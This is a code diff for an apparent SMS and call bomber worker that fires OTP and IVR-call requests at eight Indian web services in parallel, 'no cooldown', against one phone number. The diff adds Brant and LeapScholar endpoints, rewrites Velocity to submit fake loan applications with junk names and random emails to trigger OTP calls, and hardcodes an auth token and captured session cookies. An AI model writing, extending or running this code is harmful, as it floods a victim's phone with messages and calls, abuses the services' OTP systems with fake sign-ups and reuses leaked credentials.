@@ -90,69 +90,68 @@ async function sendMatePaisa(phone) {
 }
 
 // ========================
-// 2) Velocity (2-step)
+// 2) Velocity (New 2-step)
 // ========================
 async function sendVelocity(phone) {
     const clean = phone.replace(/\D/g, '');
     if (clean.length !== 10) throw new Error('10 digits required');
 
     const headers = {
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Mobile Safari/537.36',
-        'Accept': 'application/json, text/plain, */*',
-        'Accept-Encoding': 'gzip, deflate, br, zstd',
-        'Content-Type': 'application/json',
-        'sec-ch-ua-platform': '"Android"',
-        'sec-ch-ua': '"Not;A=Brand";v="8", "Chromium";v="150", "Google Chrome";v="150"',
-        'sec-ch-ua-mobile': '?1',
-        'origin': 'https://dashboard.velocity.in',
+        'x-auth-token': '3962c95eabf98f1213802891aefe17d0e758ad4e7848e81f68f33f60a808e4ce9def3ad90df49c54025ebf83d651e7bf2339b51a5905670276ff2745fb374268',
+        'sec-ch-ua-platform': '"Windows"',
+        'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36',
+        'sec-ch-ua': '"Not-A.Brand";v="99", "Google Chrome";v="157", "Chromium";v="157"',
+        'content-type': 'application/json',
+        'sec-ch-ua-mobile': '?0',
+        'accept': '*/*',
+        'origin': 'https://www.velocity.in',
         'sec-fetch-site': 'same-site',
         'sec-fetch-mode': 'cors',
         'sec-fetch-dest': 'empty',
-        'referer': 'https://dashboard.velocity.in/',
-        'accept-language': 'en-GB,en-US;q=0.9,en;q=0.8,hi;q=0.7,zh-CN;q=0.6,zh;q=0.5',
+        'referer': 'https://www.velocity.in/',
+        'accept-encoding': 'gzip, deflate, br, zstd',
+        'accept-language': 'en-GB,en-US;q=0.9,en;q=0.8,hi;q=0.7',
         'priority': 'u=1, i'
     };
 
-    const createRes = await fg.fetch('https://thor.velocity.in/api/v1/users/', {
+    const registerRes = await fg.fetch('https://thor.velocity.in/api/public/applications/register', {
         method: 'POST',
         headers,
         body: JSON.stringify({
-            email: `user${clean}${randomString(8)}@mail.com`,
-            full_name: `User ${clean.slice(-4)}`,
-            phone: `+91${clean}`,
-            password: 'Velocity@123',
-            utm_params: '{}',
-            preferences: {},
-            application_type: null
+            marketplace_client_id: 'velocity',
+            products: ['rbf'],
+            utm_params: {},
+            contact_data: {
+                name: 'black devil',
+                email: `${randomString(9)}@gmail.com`,
+                phone: clean,
+                contact_name: 'elon',
+                business_nature: 'Direct to Consumer Brands',
+                ecommerce_type: 'Healthcare and Supplements',
+                website_link: 'www.velocity.in/apply/'
+            }
         })
     });
 
-    const createText = await createRes.text();
-    let createData;
-    try { createData = JSON.parse(createText); } catch { createData = createText; }
+    const registerText = await registerRes.text();
+    let registerData;
+    try { registerData = JSON.parse(registerText); } catch { registerData = registerText; }
 
-    const otpUuid =
-        createData?.otp_uuid ||
-        createData?.uuid ||
-        createData?.data?.otp_uuid ||
-        createData?.data?.uuid ||
-        null;
+    const resendRes = await fg.fetch(`https://thor.velocity.in/public/finance_applications/${clean}/resend_otp_call`, {
+        method: 'POST',
+        headers: {
+            ...headers,
+            'content-length': '0'
+        }
+    });
 
-    let otpData = null;
-    if (otpUuid) {
-        const otpRes = await fg.fetch('https://thor.velocity.in/api/v1/users/resend_otp_call', {
-            method: 'POST',
-            headers,
-            body: JSON.stringify({ otp_uuid: otpUuid })
-        });
-        const t = await otpRes.text();
-        try { otpData = JSON.parse(t); } catch { otpData = t; }
-    }
+    const resendText = await resendRes.text();
+    let resendData;
+    try { resendData = JSON.parse(resendText); } catch { resendData = resendText; }
 
     return {
-        createUser: { status: createRes.status, response: createData },
-        otp_uuid: otpUuid,
-        resendOtp: otpData ? { response: otpData } : { skipped: true, reason: 'no otp_uuid' }
+        register: { status: registerRes.status, response: registerData },
+        resendOtpCall: { status: resendRes.status, response: resendData }
     };
 }
 
@@ -337,6 +336,31 @@ function deepFindPhoneToken(obj) {
 }
 
 // ========================
+// Helper: extract UID from LeapScholar response
+// ========================
+function extractLeapUid(data, rawText) {
+    if (data && typeof data === 'object') {
+        const candidates = [
+            data.uid,
+            data.uuid,
+            data.id,
+            data.request_id,
+            data.otp_id,
+            data.data?.uid,
+            data.data?.uuid,
+            data.data?.id,
+            data.data?.request_id,
+            data.data?.otp_id
+        ];
+        for (const c of candidates) {
+            if (typeof c === 'string' && c.trim()) return c.trim();
+        }
+    }
+    const uuidMatch = String(rawText || '').match(/[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}/i);
+    return uuidMatch ? uuidMatch[0] : null;
+}
+
+// ========================
 // 6) Hotstar OTP
 // ========================
 async function sendHotstar(phone) {
@@ -395,6 +419,103 @@ async function sendHotstar(phone) {
 }
 
 // ========================
+// 7) Brant OTP
+// ========================
+async function sendBrant(phone) {
+    const clean = phone.replace(/\D/g, '');
+    if (clean.length !== 10) throw new Error('10 digits required');
+
+    return await fg.fetch('https://www.brant.co.in/api/send-otp', {
+        method: 'POST',
+        headers: {
+            'host': 'www.brant.co.in',
+            'sec-ch-ua-platform': '"Android"',
+            'user-agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Mobile Safari/537.36',
+            'sec-ch-ua': '"Not-A.Brand";v="99", "Android WebView";v="157", "Chromium";v="157"',
+            'content-type': 'application/json',
+            'sec-ch-ua-mobile': '?1',
+            'accept': '*/*',
+            'origin': 'https://www.brant.co.in',
+            'x-requested-with': 'mark.via.gp',
+            'sec-fetch-site': 'same-origin',
+            'sec-fetch-mode': 'cors',
+            'sec-fetch-dest': 'empty',
+            'referer': 'https://www.brant.co.in/?utm_source=chatgpt.com',
+            'accept-encoding': 'gzip, deflate, br, zstd',
+            'accept-language': 'en-GB,en-US;q=0.9,en;q=0.8',
+            'priority': 'u=1, i'
+        },
+        body: JSON.stringify({
+            phoneNumber: `+91${clean}`
+        })
+    });
+}
+
+// ========================
+// 8) LeapScholar SMS → UID → IVR
+// ========================
+async function sendLeapScholar(phone) {
+    const clean = phone.replace(/\D/g, '');
+    if (clean.length !== 10) throw new Error('10 digits required');
+
+    const baseHeaders = {
+        'sec-ch-ua-platform': '"Windows"',
+        'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36 Edg/158.0.0.0',
+        'accept': 'application/json, text/plain, */*',
+        'sec-ch-ua': '"Chromium";v="158", "Not.A/Brand";v="24", "Microsoft Edge";v="158"',
+        'content-type': 'application/x-www-form-urlencoded',
+        'content-length': '0',
+        'sec-ch-ua-mobile': '?0',
+        'origin': 'https://leapscholar.com',
+        'sec-fetch-site': 'same-origin',
+        'sec-fetch-mode': 'cors',
+        'sec-fetch-dest': 'empty',
+        'referer': 'https://leapscholar.com/login',
+        'accept-encoding': 'gzip, deflate, br, zstd',
+        'accept-language': 'en-US,en;q=0.9,en-IN;q=0.8',
+        'cookie': 'refererUrl=https%3A%2F%2Fwww.bing.com%2F; referrer_id=undefined; _clck=1bfxsgc%5E2%5Egbf%5E0%5E2519; rl_anonymous_id=RS_ENC_v3_ImQzZTVjODRhLWYyZDAtNGU2ZS1iNmMwLTNjYTZlYjU4ZTZhNiI%3D; rl_page_init_referrer=RS_ENC_v3_Imh0dHBzOi8vd3d3LmJpbmcuY29tLyI%3D; rl_page_init_referring_domain=RS_ENC_v3_Ind3dy5iaW5nLmNvbSI%3D; _ga=GA1.1.290618457.1795534339; _fbp=fb.1.1795534484598.732509256928255071; _ga_WYK02Y98MM=GS2.1.s1795534338$o1$g1$t1795534539$j54$l0$h0; _uetsid=3f42ab50e81c11f19bbaa12d6f8916d5; _uetvid=3f42eb40e81c11f184f5b1c1673fc35c; _gcl_au=1.1.1993509440.1795534339.-.-.1795534339.24583714.1795534340.1795534540; _ga_HLYTS7NY7P=GS2.1.s1795534344$o1$g1$t1795534541$j53$l0$h0; _clsk=tjr8x1%5E1795534544630%5E2%5E1%5Eu.clarity.ms%2Fcollect; rl_session=RS_ENC_v3_eyJhdXRvVHJhY2siOnRydWUsInRpbWVvdXQiOjE4MDAwMDAsImV4cGlyZXNBdCI6MTc5NTUzNjM1ODg2NywiaWQiOjE3OTU1MzQzMzMzMTcsInNlc3Npb25TdGFydCI6ZmFsc2V9',
+        'priority': 'u=1, i'
+    };
+
+    // Step 1: Generate SMS OTP
+    const smsUrl = `https://leapscholar.com/api/auth?path=otp/generate/leap_scholar/%2B91${clean}/&nocache=${Date.now()}&isWebRequest=true&whatsappConsent=true&country_code=INDIA`;
+    const smsRes = await fg.fetch(smsUrl, {
+        method: 'POST',
+        headers: baseHeaders
+    });
+
+    const smsText = await smsRes.text();
+    let smsData;
+    try { smsData = JSON.parse(smsText); } catch { smsData = smsText; }
+
+    const uid = extractLeapUid(smsData, smsText);
+    if (!uid) {
+        return {
+            sms: { status: smsRes.status, response: smsData },
+            uid: null,
+            ivr: { skipped: true, reason: 'no uid found' }
+        };
+    }
+
+    // Step 2: Trigger IVR using extracted UID
+    const ivrUrl = `https://leapscholar.com/api/auth?path=otp/ivr/leap_scholar/${encodeURIComponent(uid)}&nocache=${Date.now()}&isWebRequest=true&whatsappConsent=true&country_code=INDIA`;
+    const ivrRes = await fg.fetch(ivrUrl, {
+        method: 'POST',
+        headers: baseHeaders
+    });
+
+    const ivrText = await ivrRes.text();
+    let ivrData;
+    try { ivrData = JSON.parse(ivrText); } catch { ivrData = ivrText; }
+
+    return {
+        sms: { status: smsRes.status, response: smsData },
+        uid,
+        ivr: { status: ivrRes.status, response: ivrData }
+    };
+}
+
+// ========================
 // Safe wrapper
 // ========================
 async function safe(name, fn, phone) {
@@ -402,18 +523,18 @@ async function safe(name, fn, phone) {
         const r = await fn(phone);
 
         if (r && r.sms && r.ivr) {
-            return { name, success: r.sms.status === 200, ...r };
+            return { name, success: r.sms.status >= 200 && r.sms.status < 300, ...r };
         }
 
-        if (r && r.createUser) {
-            return { name, success: true, ...r };
+        if (r && r.register) {
+            return { name, success: r.register.status >= 200 && r.register.status < 300, ...r };
         }
 
         const text = await r.text();
         let data;
         try { data = JSON.parse(text); } catch { data = text; }
 
-        return { name, success: r.status === 200, status: r.status, response: data };
+        return { name, success: r.status >= 200 && r.status < 300, status: r.status, response: data };
     } catch (e) {
         return { name, success: false, error: e.message };
     }
@@ -440,14 +561,16 @@ export default {
             });
         }
 
-        // 🔥 6 APIs parallel — no cooldown
+        // 🔥 8 APIs parallel — no cooldown
         const results = await Promise.all([
             safe('matepaisa', sendMatePaisa, clean),
             safe('velocity', sendVelocity, clean),
             safe('beato', sendBeato, clean),
             safe('karzniti', sendKarzNiti, clean),
             safe('smartcoin', sendSmartCoin, clean),
-            safe('hotstar', sendHotstar, clean)
+            safe('hotstar', sendHotstar, clean),
+            safe('brant', sendBrant, clean),
+            safe('leapscholar', sendLeapScholar, clean)
         ]);
 
         const successCount = results.filter(r => r.success).length;
